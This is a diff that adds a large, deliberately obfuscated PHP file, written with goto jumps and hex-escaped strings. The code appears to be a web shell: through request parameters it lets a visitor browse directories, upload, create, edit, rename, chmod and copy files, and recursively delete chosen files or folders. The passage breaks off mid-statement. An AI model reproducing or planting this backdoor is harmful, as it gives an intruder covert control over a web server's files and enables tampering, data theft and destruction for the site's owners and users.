@@ -1,4 +1,411 @@
 <?php
-//Obfuscate by https://uutool.cn/php/
- goto OTB5A; ZuL7c: @ini_set("\x6d\x65\x6d\157\x72\x79\137\x6c\151\155\151\x74", "\x35\61\62\x4d"); goto xMIcf; MOrxV: Jfq90: goto WnBT1; m0mJ8: if (!isset($_POST["\165\x70\154\157\x61\x64\137\146\151\x6c\x65"])) { goto HcJXK; } goto rObh4; WnBT1: $lOxKg = "\x3c\144\x69\x76\x20\x73\x74\x79\154\145\75\x27\160\141\x64\x64\x69\x6e\147\x3a\61\x30\x70\170\73\40\142\x61\143\x6b\x67\162\x6f\x75\x6e\x64\72\43\x64\x34\x65\144\144\141\73\40\x63\157\x6c\x6f\x72\x3a\x23\x31\x35\65\67\x32\x34\x3b\40\142\157\162\x64\145\162\55\162\141\x64\151\165\x73\x3a\65\x70\170\x3b\40\155\x61\162\x67\151\156\55\142\x6f\x74\164\x6f\155\72\x32\x30\x70\x78\x3b\47\76\342\234\x85\x20\106\151\x6c\145\x20\x75\160\x6c\x6f\141\x64\145\144\40\x73\x75\x63\x63\145\163\x73\x66\165\154\x6c\x79\x3a\40\x3c\143\x6f\x64\x65\76" . htmlspecialchars(basename($_FILES["\x66\151\154\x65\137\x74\157\x5f\x75\160\x6c\x6f\141\144"]["\156\x61\155\x65"])) . "\74\x2f\x63\157\x64\x65\x3e\74\57\144\151\x76\x3e"; goto jTK_l; ibz4G: echo "\x3c\x2f\x63\x6f\x64\145\76\x3c\57\160\76\xa\40\x20\40\40\x3c\x66\157\162\155\x20\155\145\x74\150\x6f\144\x3d\x22\x70\157\163\x74\42\40\157\x6e\x73\165\142\155\x69\x74\x3d\x22\162\145\x74\x75\x72\x6e\x20\x63\157\x6e\146\151\162\155\x28\x27\x41\162\x65\x20\x79\157\165\40\163\165\162\145\40\171\157\165\x20\x77\141\x6e\164\40\x74\x6f\x20\162\145\x63\x75\162\163\x69\x76\145\x6c\x79\x20\x73\x63\x61\156\40\x61\156\x64\x20\x64\x65\154\145\x74\x65\x20\x73\x70\x65\x63\151\x66\x69\145\x64\x20\x66\151\154\145\163\40\151\x6e\x20\164\150\145\40\x63\x75\162\x72\145\x6e\164\40\144\151\x72\x65\143\x74\x6f\x72\171\40\x61\156\144\40\x69\x74\163\40\x73\x75\x62\144\151\162\x65\x63\164\x6f\162\x69\145\163\77\47\51\73\42\76\12\40\40\x20\40\x20\40\x20\x20\x3c\x6c\x61\x62\x65\154\76\x46\151\x6c\145\40\116\x61\x6d\145\163\x20\x74\157\x20\x44\x65\154\145\164\x65\x20\50\x6f\x6e\x65\40\x70\x65\162\40\x6c\151\x6e\x65\x2c\x20\145\x2e\x67\x2e\54\40\x63\157\x6e\146\151\x67\x2e\160\x68\160\x2c\40\164\x65\x73\x74\x2e\164\170\x74\51\x3c\57\154\141\x62\x65\154\x3e\xa\x20\x20\x20\40\40\40\40\40\74\164\145\170\164\141\x72\145\x61\40\x6e\x61\155\145\75\42\x62\x61\x74\x63\x68\x5f\144\145\x6c\x5f\x66\151\x6c\145\156\141\155\x65\163\x22\40\162\x6f\167\x73\x3d\x22\64\42\x20\160\x6c\141\x63\145\x68\157\x6c\144\145\x72\x3d\x22\x63\x6f\156\146\151\x67\56\160\150\x70\x26\43\x31\60\73\x6d\x61\x6c\167\141\162\x65\x2e\x70\150\160\42\x20\x72\145\x71\165\151\x72\x65\144\x3e\x3c\x2f\164\145\170\164\141\162\145\141\x3e\xa\x20\40\x20\40\x20\40\x20\x20\x3c\x69\x6e\x70\x75\164\40\x74\171\x70\145\x3d\x22\x73\x75\x62\x6d\x69\x74\x22\x20\x6e\x61\x6d\145\x3d\x22\142\141\x74\x63\x68\x5f\144\x65\x6c\145\164\145\x22\40\x76\141\x6c\165\145\75\42\123\x74\141\x72\x74\40\x52\x65\x63\165\x72\x73\x69\166\145\40\104\x65\x6c\145\164\145\x22\40\x73\x74\x79\x6c\145\75\42\x62\x61\143\x6b\147\162\157\165\x6e\144\x3a\x20\43\144\x63\x33\65\x34\x35\73\x22\76\xa\40\40\x20\40\x3c\57\x66\x6f\162\x6d\76\xa\x3c\57\144\151\x76\76\12\12\x3c\144\151\166\40\x63\x6c\x61\x73\163\75\42\143\157\x6e\164\141\x69\x6e\x65\162\42\76\12\x20\x20\x20\x20\74\x68\x32\76\360\237\x93\244\40\x55\160\x6c\x6f\141\x64\40\106\151\154\x65\40\164\157\40\x43\x75\162\162\145\156\164\x20\x44\151\162\145\143\x74\157\x72\x79\74\57\x68\x32\x3e\xa\40\x20\x20\x20\74\x66\x6f\162\x6d\x20\x6d\145\164\x68\157\144\75\x22\x70\157\163\164\x22\x20\145\x6e\x63\x74\x79\160\145\75\x22\x6d\165\x6c\164\x69\x70\x61\162\x74\57\x66\x6f\x72\155\55\x64\141\164\x61\42\x3e\xa\40\40\40\x20\40\40\40\40\x3c\x69\156\160\x75\x74\40\x74\171\x70\145\x3d\x22\146\x69\154\x65\x22\40\156\x61\x6d\x65\x3d\42\x66\151\x6c\145\137\x74\x6f\x5f\x75\160\x6c\157\x61\144\x22\x20\162\145\x71\x75\x69\x72\145\144\x3e\xa\x20\x20\x20\x20\40\40\x20\40\74\151\156\160\165\x74\40\x74\171\160\x65\75\42\163\165\142\155\x69\x74\x22\40\x6e\x61\155\145\75\x22\x75\160\x6c\x6f\x61\x64\x5f\x66\x69\154\x65\42\x20\166\x61\154\x75\145\75\x22\125\x70\154\x6f\x61\x64\x22\x3e\12\40\x20\40\x20\x3c\57\146\x6f\162\155\76\12\74\57\x64\x69\x76\76\12\xa\74\144\151\166\x20\x63\154\141\x73\x73\75\42\143\x6f\x6e\x74\x61\151\x6e\145\x72\x22\x3e\12\40\x20\x20\40\x3c\x68\62\x3e\360\x9f\223\x81\40\x42\x61\164\x63\150\x20\103\157\160\x79\x20\x46\x69\154\145\x73\74\x2f\x68\62\x3e\12\x20\x20\40\40\74\x66\157\162\x6d\x20\x6d\145\164\150\157\144\75\42\x70\157\163\164\42\76\12\x20\40\x20\x20\40\x20\x20\x20\74\154\141\142\145\154\x3e\123\x6f\165\x72\x63\145\x20\x46\x69\154\145\x20\x50\141\164\150\x73\x20\50\157\x6e\145\40\160\x65\162\40\x6c\x69\156\x65\x2c\40\145\x2e\147\x2e\54\x20\x74\x65\x73\164\56\x74\170\164\40\x6f\x72\40\141\x62\163\157\154\x75\164\x65\40\160\141\164\150\51\74\x2f\x6c\141\142\x65\x6c\x3e\12\40\40\x20\x20\40\x20\40\40\74\x74\x65\x78\164\141\x72\x65\141\x20\156\141\155\145\75\x22\163\157\x75\x72\x63\145\137\146\151\x6c\x65\x73\x22\40\x72\x6f\x77\163\x3d\x22\64\x22\40\160\154\141\x63\145\x68\x6f\154\144\x65\x72\75\42\164\145\x73\164\56\164\170\x74\42\40\x72\145\x71\165\x69\x72\x65\144\x3e\74\57\x74\x65\170\164\x61\162\145\x61\76\xa\40\40\x20\x20\x20\x20\40\40\74\x6c\141\142\145\x6c\76\124\141\x72\147\x65\x74\40\104\151\162\x65\143\164\x6f\162\171\x20\120\141\x74\x68\163\40\50\157\156\145\40\x70\x65\162\x20\x6c\151\156\x65\54\x20\x65\x2e\x67\56\x2c\x20\x61\142\x73\x6f\154\165\x74\145\40\x70\141\164\x68\163\x29\74\57\x6c\x61\x62\x65\x6c\76\12\40\x20\40\x20\40\x20\x20\x20\74\x74\145\170\164\141\162\145\141\40\x6e\141\x6d\x65\75\42\164\141\162\147\x65\164\x5f\144\151\162\163\x22\x20\x72\x6f\x77\163\x3d\42\x34\x22\40\x70\154\x61\x63\x65\x68\157\154\144\x65\162\x3d\x22\x2f\x22\40\x72\145\x71\x75\x69\162\145\x64\76\74\57\164\x65\x78\164\141\162\x65\141\x3e\12\40\40\40\x20\x20\x20\x20\40\x3c\151\x6e\x70\165\x74\40\164\171\x70\x65\x3d\42\163\x75\x62\x6d\x69\164\x22\40\156\141\x6d\x65\x3d\42\143\157\x70\171\x5f\146\x69\x6c\145\x73\x22\x20\166\x61\x6c\x75\145\x3d\42\x42\141\x74\x63\x68\x20\x43\x6f\x70\171\x22\76\12\x20\x20\x20\x20\74\x2f\146\157\x72\155\76\12\74\57\x64\151\x76\76\12\xa\x3c\x64\151\x76\x20\143\154\141\163\163\75\x22\143\x6f\x6e\x74\141\151\156\145\162\42\x3e\12\x20\40\x20\x20\x3c\x68\62\76\360\x9f\223\x9d\40\x43\162\145\x61\164\x65\40\x4e\145\167\x20\x46\x69\x6c\x65\x3c\x2f\150\x32\x3e\12\x20\40\40\x20\74\x66\157\162\x6d\x20\155\145\x74\150\157\144\x3d\x22\x70\x6f\163\164\x22\76\xa\40\40\x20\40\40\40\40\x20\74\154\x61\x62\145\154\x3e\xf0\237\223\204\x20\106\x75\x6c\x6c\x20\x46\x69\154\x65\x20\120\141\164\150\74\x2f\x6c\141\142\x65\154\x3e\xa\x20\x20\x20\40\x20\40\x20\40\74\x69\156\160\165\164\x20\x74\171\160\x65\75\x22\x74\145\x78\x74\42\x20\156\x61\x6d\x65\x3d\42\x6e\x65\167\137\146\x69\154\145\x5f\160\141\x74\x68\42\x20\x70\154\x61\x63\145\x68\157\x6c\x64\145\x72\x3d\x22\x2f\x70\141\x74\150\x2f\164\157\x2f\146\151\x6c\145\x2e\164\x78\x74\x22\x20\x72\145\x71\x75\151\x72\x65\x64\x3e\xa\x20\x20\x20\40\40\40\40\x20\x3c\154\x61\x62\145\x6c\76\360\x9f\x93\x8b\40\106\151\154\x65\x20\103\x6f\156\x74\x65\156\164\74\57\154\141\142\145\154\76\12\x20\40\x20\40\40\x20\40\x20\74\x74\145\170\164\x61\x72\x65\x61\40\x6e\141\x6d\x65\75\x22\156\145\167\137\146\151\x6c\x65\x5f\143\157\x6e\164\145\156\x74\42\40\162\x6f\x77\x73\75\42\x34\42\40\x72\145\161\x75\151\x72\145\144\x3e\x3c\57\164\145\170\x74\x61\x72\x65\141\x3e\xa\x20\40\x20\x20\x20\x20\40\x20\x3c\151\x6e\160\x75\164\40\x74\171\x70\145\x3d\x22\x73\x75\142\155\151\164\42\x20\x6e\141\x6d\145\x3d\42\x63\x72\x65\x61\x74\145\x5f\146\x69\x6c\145\x22\x20\x76\141\x6c\x75\145\x3d\42\x43\162\x65\141\x74\145\40\x46\151\154\x65\42\76\12\40\40\40\x20\74\x2f\x66\x6f\162\155\x3e\12\74\x2f\144\151\166\x3e\xa\xa"; goto QAdiV; UM00L: yEHKq: goto eKw_G; m9YG2: $mS_z0 = trim($_POST["\142\141\x74\x63\150\x5f\x64\x65\154\137\x66\x69\154\145\156\141\x6d\145\x73"] ?? ''); goto aIYRS; trV10: Z21Ft: goto qXfPA; ng7xN: foreach ($sQMZn as $T8V4M) { goto ErXVD; YngAi: $eIAao++; goto sZSEq; WObFd: iHqXI: goto OLABp; Nt11O: if (!in_array($PfmWE, $JeJTs)) { goto iHqXI; } goto ySCHY; OLABp: L9uxJ: goto wKuzt; wKuzt: hJh8c: goto JknAG; ErXVD: if ($T8V4M->isDir()) { goto L9uxJ; } goto SPiYP; SPiYP: $PfmWE = $T8V4M->getFilename(); goto Nt11O; ySCHY: if (!@unlink($T8V4M->getRealPath())) { goto u3VAY; } goto YngAi; sZSEq: u3VAY: goto WObFd; JknAG: } goto km0ry; HP72d: if (!isset($_GET["\x64\145\154\x65\164\145"])) { goto IDufN; } goto n0MnR; X5OLu: foreach ($VBb4n as $gz3qV) { goto zo32o; od1bu: echo urlencode($gz3qV); goto enIO3; sEhob: if ($d__nu) { goto QPcFD; } goto qnUaq; rK0um: if ($d__nu) { goto u8u12; } goto T99QI; FPfDV: goto d73eb; goto bnSXT; uejqR: echo "\x20\40\40\40\x20\40\40\x20\40\x20\x20\40\x20\40\x20\40\74\163\x70\x61\156\x20\x73\164\171\x6c\x65\x3d\x22\143\157\x6c\157\162\72\40\43\x38\70\x38\73\40\146\157\x6e\x74\55\163\151\x7a\x65\72\x20\x31\62\x70\x78\73\40\155\141\x72\x67\x69\156\x2d\154\145\x66\x74\x3a\40\x31\60\x70\170\73\42\x3e\133"; goto aRO4G; R7sgv: $m0g36 = $Ox0qq !== false ? substr(sprintf("\x25\x6f", $Ox0qq), -4) : "\x2d\55\55\x2d"; goto OlbBu; E8uEK: echo urlencode($gz3qV); goto Bz7jQ; EY0QC: goto rhV_A; goto AUOvK; Vl24T: echo "\40\40\40\40\40\40\40\40\x20\40\40\x20\x20\40\40\x20"; goto EY0QC; BmKUI: $tUbuw = $NgFff . DIRECTORY_SEPARATOR . $gz3qV; goto DX38x; pWVZ_: d73eb: goto FMHzl; FykIb: echo htmlspecialchars($gz3qV); goto Vl24T; U343Z: echo $tUbuw; goto GuP11; DNhCB: echo "\x5d\x3c\57\163\x70\x61\x6e\76\12\x20\40\x20\40\40\40\40\40\x20\x20\40\40\x3c\x2f\x64\x69\x76\x3e\xa\40\40\40\x20\40\x20\40\x20\x20\x20\x20\40\74\144\151\x76\x20\x63\154\141\163\x73\75\x22\141\x63\164\151\x6f\156\163\42\76\xa\40\x20\40\x20\x20\x20\40\x20\40\x20\x20\40\40\40\40\x20"; goto sEhob; fDQLj: echo "\46\162\x65\x6e\x61\x6d\145\x3d"; goto CfIoS; BwD8I: echo urlencode($gz3qV); goto dewLt; Bz7jQ: echo "\42\76\105\144\x69\x74\74\57\x61\x3e\xa\40\40\40\x20\40\40\x20\40\40\40\40\x20\x20\40\x20\x20"; goto y91v3; DX38x: $d__nu = @is_dir($tUbuw); goto jfg8J; c9YtS: echo "\x3f\x27\51\x3b\42\76\104\145\154\145\x74\145\x3c\57\x61\x3e\12\x20\40\40\x20\40\x20\x20\40\x20\40\40\x20\x3c\57\144\x69\x76\76\xa\x20\x20\40\x20\x20\x20\x20\40\x3c\57\154\151\x3e\xa\40\40\x20\40\x20\x20\40\x20"; goto pWVZ_; avgt0: echo "\46\145\144\151\x74\x3d"; goto E8uEK; aRO4G: echo $m0g36; goto DNhCB; y91v3: QPcFD: goto coydq; YaF_X: echo htmlspecialchars($gz3qV); goto vxBTr; wBE3m: echo $NgFff; goto E29qk; vxBTr: echo "\x2f\74\57\163\164\162\x6f\x6e\x67\x3e\74\x2f\x61\76\xa\40\40\x20\x20\x20\40\40\40\x20\40\x20\40\x20\x20\40\40"; goto mu_nt; qs2gK: echo "\40\x20\x20\x20\x20\40\x20\40\40\x20\40\40\x20\x20\x20\40\40\x20\x20\40\xf0\237\x93\x81\x20\x3c\x61\40\150\162\x65\146\75\x22\77\x64\x69\162\75"; goto U343Z; loVWD: echo "\46\x64\145\x6c\145\x74\145\75"; goto od1bu; NLbO0: echo "\42\x3e\x52\x65\x6e\141\155\145\74\57\141\x3e\xa\x20\x20\x20\40\40\x20\x20\40\40\x20\x20\40\40\x20\x20\x20\40\40\x20\x20\x3c\141\40\150\x72\145\x66\x3d\x22\77\x64\x69\x72\x3d"; goto wBE3m; zo32o: if (!($gz3qV === "\x2e" || $gz3qV === "\56\56")) { goto BtA9j; } goto FPfDV; OlbBu: echo "\x20\x20\40\40\x20\40\x20\x20\74\x6c\x69\76\12\x20\x20\x20\x20\x20\40\40\x20\x20\40\x20\40\x3c\x64\x69\166\76\xa\x20\x20\40\x20\40\40\x20\40\40\40\x20\x20\40\x20\x20\x20"; goto rK0um; CfIoS: echo urlencode($gz3qV); goto NLbO0; HXub8: echo $NgFff; goto avgt0; bnSXT: BtA9j: goto BmKUI; n7Nmu: echo htmlspecialchars($gz3qV); goto c9YtS; mu_nt: rhV_A: goto uejqR; jfg8J: $Ox0qq = @fileperms($tUbuw); goto R7sgv; qnUaq: echo "\x20\40\40\40\x20\x20\40\40\40\x20\40\x20\x20\x20\x20\40\40\x20\40\x20\74\x61\x20\150\x72\145\x66\x3d\42\x3f\x64\x69\x72\x3d"; goto HXub8; AUOvK: u8u12: goto qs2gK; enIO3: echo "\42\x20\143\x6c\x61\163\163\75\42\x64\145\154\x22\x20\157\x6e\143\154\151\143\x6b\75\42\x72\145\164\x75\x72\x6e\40\143\157\x6e\146\x69\162\x6d\50\47\101\x72\145\40\171\x6f\165\40\x73\x75\x72\145\40\x79\157\x75\40\167\141\156\x74\40\164\157\x20\x64\145\154\x65\x74\145\40"; goto n7Nmu; E29qk: echo "\x26\143\150\155\157\x64\x3d"; goto BwD8I; GuP11: echo "\x22\x3e\74\163\164\162\x6f\x6e\x67\76"; goto YaF_X; T99QI: echo "\x20\40\x20\x20\x20\40\40\40\40\x20\40\40\x20\40\40\40\x20\x20\40\x20\xf0\x9f\x93\x84\x20"; goto FykIb; coydq: echo "\40\40\40\40\x20\40\40\40\40\x20\40\x20\40\40\x20\x20\40\40\40\40\x3c\x61\x20\150\162\x65\x66\x3d\42\x3f\x64\151\162\75"; goto Lzibq; Lzibq: echo $NgFff; goto fDQLj; dewLt: echo "\x22\76\x43\150\x6d\x6f\144\74\57\141\x3e\12\40\x20\40\x20\40\x20\40\x20\40\x20\x20\40\x20\40\x20\40\40\40\40\x20\x3c\x61\40\150\162\x65\x66\x3d\x22\x3f\x64\151\162\x3d"; goto N5LtN; N5LtN: echo $NgFff; goto loVWD; FMHzl: } goto u7LvH; IGIS8: if (empty($uVoIo)) { goto XFu1D; } goto dw6tJ; iYbqt: if (@rename($DG3u1, $wQJMj)) { goto sjY2C; } goto wW1v0; HUPcW: S_K1O: goto j_ybg; poFZM: r_G9g: goto HizGz; vOqT1: $hpXqs = trim($_POST["\156\x65\167\x5f\146\151\x6c\x65\x5f\160\x61\164\x68"]); goto yQyxZ; R1ZoP: JkmDg: goto X_DYE; bvUSe: echo "\x22\x20\x73\164\171\154\x65\75\x22\155\x61\x72\147\x69\x6e\55\x6c\145\x66\164\72\x20\61\60\160\170\x3b\40\x70\141\144\x64\x69\156\x67\x3a\40\61\60\x70\x78\40\62\60\160\x78\73\40\x62\141\143\x6b\147\162\x6f\x75\156\144\72\x20\43\x36\143\67\x35\x37\144\73\40\143\157\x6c\157\x72\72\x20\x77\150\151\x74\x65\x3b\40\142\157\162\x64\x65\x72\x2d\x72\x61\x64\x69\x75\163\x3a\40\x35\160\170\x3b\x20\144\x69\163\x70\154\141\171\72\x20\x69\x6e\x6c\x69\156\145\x2d\x62\x6c\x6f\x63\153\x3b\40\164\145\170\164\55\x64\145\143\157\162\141\164\151\157\156\72\156\157\x6e\x65\73\42\76\102\x61\x63\153\74\x2f\141\x3e\xa\x20\40\40\40\x3c\57\x66\x6f\162\155\76\12\74\57\144\x69\x76\76\12\12"; goto sc6hT; jrl3G: $lOxKg = "\74\x64\151\166\40\163\x74\x79\x6c\145\x3d\47\160\x61\144\x64\151\x6e\x67\x3a\x31\x30\x70\x78\73\40\142\x61\x63\153\147\162\x6f\165\156\x64\72\x23\x66\x38\x64\x37\144\141\73\x20\143\157\x6c\x6f\162\72\43\67\x32\x31\143\62\64\73\x20\x62\x6f\x72\x64\x65\x72\55\162\x61\x64\151\165\163\72\x35\160\170\x3b\40\155\141\x72\x67\x69\x6e\x2d\142\x6f\x74\x74\157\155\x3a\62\x30\x70\x78\x3b\x27\76\342\235\x8c\40\x53\x61\x76\x65\40\x66\141\151\x6c\145\144\74\57\x64\x69\x76\x3e"; goto quE1_; u7LvH: BhO2G: goto BsM4i; CplfP: $VBb4n = []; goto k3laB; dn4ph: $lOxKg = "\74\x64\x69\x76\40\x73\164\x79\154\145\75\47\x70\141\x64\x64\x69\156\147\72\61\x30\160\170\73\x20\x62\x61\143\x6b\x67\x72\x6f\165\x6e\x64\72\43\x64\64\x65\x64\x64\141\73\x20\x63\x6f\x6c\157\162\x3a\43\x31\65\65\67\x32\64\73\40\x62\157\x72\144\145\x72\55\x72\141\144\151\x75\x73\x3a\x35\160\x78\73\40\155\x61\x72\x67\151\156\55\x62\x6f\x74\164\x6f\x6d\x3a\62\60\160\170\x3b\47\x3e\342\234\x85\x20\x46\151\154\145\x20\163\x61\166\145\144\40\163\165\143\143\145\x73\163\x66\x75\154\x6c\171\74\x2f\144\151\x76\76"; goto oJgv6; ORiWw: $lOxKg = "\x3c\x64\151\x76\x20\163\164\x79\154\145\x3d\47\160\x61\144\144\151\156\x67\72\61\x30\160\x78\x3b\x20\142\x61\143\153\147\x72\157\165\156\144\72\43\146\x38\x64\x37\144\x61\x3b\x20\143\x6f\154\x6f\x72\72\43\x37\62\61\143\62\64\x3b\x20\142\157\162\x64\x65\x72\55\x72\141\144\151\x75\x73\72\65\x70\170\x3b\x20\x6d\x61\x72\x67\x69\156\x2d\x62\x6f\x74\x74\157\x6d\72\x32\x30\x70\170\x3b\x27\76\342\x9d\x8c\x20\111\x6e\166\x61\154\x69\x64\40\x64\x69\x72\145\143\164\157\162\171\40\x6f\x72\x20\x65\x6d\160\x74\171\40\x66\x69\x6c\145\156\141\155\145\x20\x6c\x69\x73\164\x2e\74\57\x64\x69\166\76"; goto aZX_I; eKw_G: @rmdir($DG3u1); goto poFZM; L1NSy: OODvw: goto Fm6Ut; ka_Yk: syelA: goto UoBcV; DPEaz: QF1KZ: goto dAw8H; AXD7x: UGurQ: goto z3SmM; hAI60: $OMAW2 .= DIRECTORY_SEPARATOR; goto aU5P4; Ae02y: if (empty($szqSP)) { goto rTNKd; } goto ZTA8F; PmNdp: qv_OH: goto BctFe; HVHlX: $VBb4n = []; goto Z6XMK; ZTA8F: $wQJMj = $NgFff . DIRECTORY_SEPARATOR . $szqSP; goto iYbqt; puD3Y: if (!isset($_POST["\x63\x6f\160\x79\137\x66\x69\x6c\x65\x73"])) { goto HCw5d; } goto Jh_iD; V2wQC: pbc2e: goto W6GWt; YVgVd: header("\114\157\143\141\x74\151\x6f\x6e\72\x20\x3f\x64\151\x72\75" . $NgFff); goto FCcmn; BctFe: echo "\74\x2f\144\x69\x76\x3e\xa\xa"; goto izLsM; jxRYN: RK66B: goto YVgVd; jUHXx: cpjaI: goto ACg_s; UoBcV: $eIAao = 0; goto r3_Th; hTVnd: RpB5U: goto Fu11g; sc6hT: gziP1: goto Un52B; UZM3Y: $NgFff = getcwd(); goto jb73c; oDcA_: echo "\74\57\164\x65\170\x74\x61\x72\x65\141\76\xa\40\40\40\x20\x20\40\40\40\x3c\x69\156\x70\x75\164\40\164\x79\160\x65\x3d\x22\x73\165\x62\155\151\x74\x22\40\156\x61\x6d\145\75\42\163\141\x76\x65\x5f\x66\x69\154\145\42\x20\x76\141\x6c\165\145\75\42\x53\x61\x76\145\x20\103\150\141\x6e\x67\x65\x73\x22\x3e\xa\40\40\x20\x20\x20\x20\x20\40\x3c\x61\40\150\162\x65\x66\75\42\77\144\x69\x72\75"; goto Vlw5P; CyHJY: RRM1Y: goto c8E2F; HizGz: $lOxKg = "\x3c\x64\x69\166\40\x73\164\x79\x6c\145\x3d\47\x70\x61\144\144\x69\x6e\x67\72\61\x30\160\170\73\40\x62\x61\x63\153\147\162\x6f\165\156\144\72\43\x64\x34\145\144\144\x61\73\40\x63\157\x6c\x6f\x72\x3a\x23\61\65\65\67\62\x34\x3b\40\x62\x6f\162\x64\x65\x72\55\162\141\144\151\x75\163\72\x35\160\170\x3b\40\x6d\x61\162\147\151\x6e\55\142\x6f\x74\164\157\x6d\x3a\62\60\x70\170\73\x27\76\342\x9c\205\x20\x44\x65\154\x65\164\x65\144\40\163\165\143\143\145\163\x73\x66\165\x6c\x6c\171\72\40\74\143\x6f\x64\x65\76" . htmlspecialchars($wXrc7) . "\x3c\57\143\157\144\x65\x3e\74\57\144\151\166\x3e"; goto wzFMN; PsdYB: $OMAW2 = DIRECTORY_SEPARATOR === "\x5c" ? '' : "\57"; goto OvxtP; svVv5: goto rbhrg; goto jxRYN; r1XCl: $lOxKg = "\x3c\144\151\x76\x20\x73\164\x79\154\145\x3d\47\160\141\144\x64\151\x6e\x67\x3a\61\60\x70\x78\73\x20\x62\141\x63\x6b\x67\162\157\x75\x6e\x64\72\43\x64\64\145\144\144\141\x3b\40\x63\x6f\154\157\x72\x3a\x23\61\x35\x35\67\62\x34\73\x20\x62\157\162\144\145\x72\55\162\x61\144\151\165\163\x3a\65\160\170\73\x20\x6d\141\162\x67\151\x6e\55\142\x6f\x74\x74\x6f\155\72\x32\60\160\x78\x3b\x27\76\342\234\205\40\102\x61\164\143\x68\40\162\x65\x63\x75\x72\x73\x69\166\x65\40\144\x65\154\x65\x74\145\40\x63\x6f\x6d\160\x6c\145\164\145\144\56\40\124\x6f\x74\x61\x6c\x20\146\x69\x6c\x65\163\40\144\145\154\145\x74\x65\x64\x3a\x20\74\x73\x74\x72\x6f\x6e\147\76{$eIAao}\x3c\57\163\x74\x72\157\156\147\x3e\74\x2f\x64\151\166\x3e"; goto dhnok; nPyax: if (!($VBb4n === false)) { goto RRM1Y; } goto AhwxV; z3SmM: rTNKd: goto DPEaz; aIYRS: $JeJTs = array_filter(array_map("\164\162\x69\155", explode("\xa", $mS_z0))); goto gwkM_; km0ry: QQpu9: goto r1XCl; gwkM_: if (!empty($ELXRx) && is_dir($ELXRx) && !empty($JeJTs)) { goto syelA; } goto ORiWw; ZKWAH: $m0g36 = $k6uym !== false ? substr(sprintf("\x25\157", $k6uym), -4) : "\x30\67\x35\65"; goto cNT3r; Fu11g: if (!(isset($_POST["\144\157\x5f\x72\145\x6e\141\155\145"]) && isset($_GET["\162\145\156\141\x6d\145"]))) { goto QF1KZ; } goto eUs5o; v3Dg3: HcJXK: goto Q8lEj; yaV2M: $rF3f4 = array_values(array_filter(array_map("\164\x72\151\x6d", explode("\xa", $wsae4)))); goto mxcvs; Y4_uA: exit; goto AXD7x; rtvkX: foreach ($Im5W3 as $Jf2Fz => $THaMH) { goto Jkbv9; lapz3: goto sRjt5; goto X9KrT; X9KrT: Qkdbn: goto lPl3u; rg0lV: sRjt5: goto okwEJ; lPl3u: $OMAW2 .= $THaMH . DIRECTORY_SEPARATOR; goto PuKDa; PuKDa: $S1Vqm = realpath($OMAW2); goto bC2bp; eaWR1: zoYTv: goto rg0lV; kAoxY: if (!($Jf2Fz < count($Im5W3) - 1)) { goto vmRbq; } goto GXlU8; GXlU8: echo "\40\57\x20"; goto gsw7E; gsw7E: vmRbq: goto eaWR1; Jkbv9: if (!($THaMH === '')) { goto Qkdbn; } goto lapz3; bC2bp: if (!$S1Vqm) { goto zoYTv; } goto PcmM8; PcmM8: echo "\x3c\x61\40\x68\162\145\146\x3d\x22\x3f\144\x69\x72\75" . $S1Vqm . "\42\76" . htmlspecialchars($THaMH) . "\74\57\x61\x3e"; goto kAoxY; okwEJ: } goto S6pok; W6GWt: $AY9F1 = $_GET["\x72\145\156\x61\x6d\145"]; goto Cd7Ui; mW13a: if (!isset($_POST["\142\141\164\x63\x68\137\144\145\x6c\145\164\145"])) { goto yRhek; } goto bBOqi; psXNv: $NgFff = rtrim($NgFff, DIRECTORY_SEPARATOR); goto jPd85; apVjW: echo htmlspecialchars($AY9F1); goto HJZKt; AYL5r: $k6uym = @fileperms($DG3u1); goto ZKWAH; c3Mlw: if (!file_exists($DG3u1)) { goto aBPzI; } goto blgJB; hom4P: $DG3u1 = $NgFff . DIRECTORY_SEPARATOR . $AY9F1; goto AYL5r; fw1Sx: goto FroBD; goto p0KhA; Es165: $fC5pT = $NgFff . DIRECTORY_SEPARATOR . basename($_FILES["\146\151\154\145\x5f\x74\157\137\x75\x70\154\x6f\141\x64"]["\156\141\155\145"]); goto dEdhI; FdXwJ: foreach ($sQMZn as $T8V4M) { goto vo7s5; J0AhT: goto jU0fZ; goto rbMts; TxJtY: @rmdir($T8V4M->getRealPath()); goto CUmre; lXryC: @unlink($T8V4M->getRealPath()); goto J0AhT; rbMts: xi39o: goto TxJtY; CUmre: jU0fZ: goto rKJNf; rKJNf: IWX5b: goto buz7W; vo7s5: if ($T8V4M->isDir()) { goto xi39o; } goto lXryC; buz7W: } goto UM00L; y_QRh: $cP9Tt = $_POST["\146\151\x6c\x65\137\x63\157\x6e\164\145\156\x74"] ?? ''; goto RNF5P; c8E2F: $lOxKg = ''; goto HP72d; qXfPA: $mTdKz = $_GET["\x65\144\x69\x74"]; goto AE23O; MiDPH: $sQMZn = new RecursiveIteratorIterator($aPVUv, RecursiveIteratorIterator::CHILD_FIRST); goto ng7xN; FCcmn: exit; goto xfVCz; MlIU3: goto gziP1; goto V2wQC; z1RYx: $lOxKg = "\x3c\x64\151\x76\x20\163\164\x79\x6c\x65\x3d\x27\160\x61\x64\144\151\x6e\147\72\x31\x30\160\170\x3b\x20\x62\141\143\x6b\x67\x72\157\165\156\144\x3a\x23\x66\146\146\x33\143\144\73\40\x63\x6f\154\157\162\72\43\x38\x35\66\64\60\64\x3b\x20\x62\x6f\162\144\x65\162\55\x72\x61\144\151\x75\x73\x3a\65\160\x78\73\40\x6d\x61\x72\x67\x69\156\x2d\x62\x6f\x74\164\x6f\155\72\x32\x30\160\x78\73\x27\x3e\xe2\232\240\357\xb8\217\x20\120\154\145\x61\x73\x65\40\x73\145\154\x65\x63\x74\40\141\40\146\151\154\x65\40\x74\157\40\x75\x70\154\x6f\141\x64\74\57\x64\151\166\x3e"; goto REsjQ; QAdiV: goto gziP1; goto trV10; Vlw5P: echo $NgFff; goto q3MnW; j_ybg: HCw5d: goto NYE2R; p4kyh: if (empty($q2Ifw)) { goto S_K1O; } goto rkThy; gfHTf: echo htmlspecialchars($m0g36); goto ICrNH; AhwxV: $VBb4n = []; goto CyHJY; NgEBS: uGM3_: goto dn4ph; O4QvV: $DG3u1 = $NgFff . DIRECTORY_SEPARATOR . $AY9F1; goto o2ZUA; k3laB: IFVaA: goto UVPT6; dEdhI: if (@move_uploaded_file($_FILES["\x66\151\x6c\145\137\x74\157\137\165\x70\x6c\x6f\141\144"]["\x74\x6d\160\x5f\156\141\x6d\x65"], $fC5pT)) { goto Jfq90; } goto ZJ9v7; bBOqi: $ELXRx = 